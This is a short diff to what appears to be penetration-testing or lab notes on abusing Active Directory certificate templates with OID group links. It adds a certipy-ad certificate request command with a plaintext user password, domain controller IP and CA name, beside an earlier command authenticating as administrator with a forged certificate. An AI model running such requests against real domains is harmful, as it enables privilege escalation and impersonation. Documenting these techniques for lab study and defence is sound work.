@@ -377,4 +377,13 @@ certipy-ad auth  -pfx administrator_f5c613b3-bfb9-4e4b-980a-1a80242d2ab4.pfx -ld
 ----------------
 
 - If a principal (user or computer) has enrollment rights on a certificate template configured with an issuance policy that has an OID group link, then this principal can enroll a certificate that allows obtaining access to the environment as a member of the group specified in the OID group link.
-- 
+- Nxc, I added the `keysize` stuff due to the keylimit issue-:
+
+```bash
+certipy-ad req -target dc01.kitsune.local -u "ranch@kitsune.local"  -p "R@nch2026\!" -dc-ip "10.1.168.133" -template Kitsune-User -ca kitsune-DC01-CA  -key-size 4096  -debug
+```
+
+<img width="1915" height="615" alt="image" src="https://github.com/user-attachments/assets/b80414e7-e276-4d98-ba99-f34cef02a3cf" />
+
+
+-----------------
